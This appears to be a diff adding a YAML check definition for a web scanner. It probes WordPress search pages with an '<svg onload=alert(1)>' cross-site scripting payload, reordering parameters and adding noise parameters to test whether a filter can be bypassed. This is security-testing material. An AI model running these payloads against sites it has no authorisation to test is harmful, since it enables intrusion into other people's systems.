@@ -1,0 +1,48 @@
+# A skill that runs: wp-bypass-search-param-order, produced by the skill compiler.
+#
+# Honesty note: parameter reordering checks filter scope; the markers are inert strings the probe never executes.
+name: wp-bypass-search-param-order
+version: 1
+domain: web
+description: Checks whether a search-reflection filter binds to one parameter order by reordering s and
+  post_type and appending benign noise parameters.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: plain
+  tool: http
+  args:
+    url: '{target}{path}/?s=<svg onload=alert(1)>'
+- id: reordered
+  tool: http
+  args:
+    url: '{target}{path}/?post_type=post&s=<svg onload=alert(1)>'
+- id: noise
+  tool: http
+  args:
+    url: '{target}{path}/?s=<svg onload=alert(1)>&orderby=date'
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-wp-bypass-search-param-order
+  severity: medium
+notes: 'Honesty note: parameter reordering checks filter scope; the markers are inert strings the probe
+  never executes.'
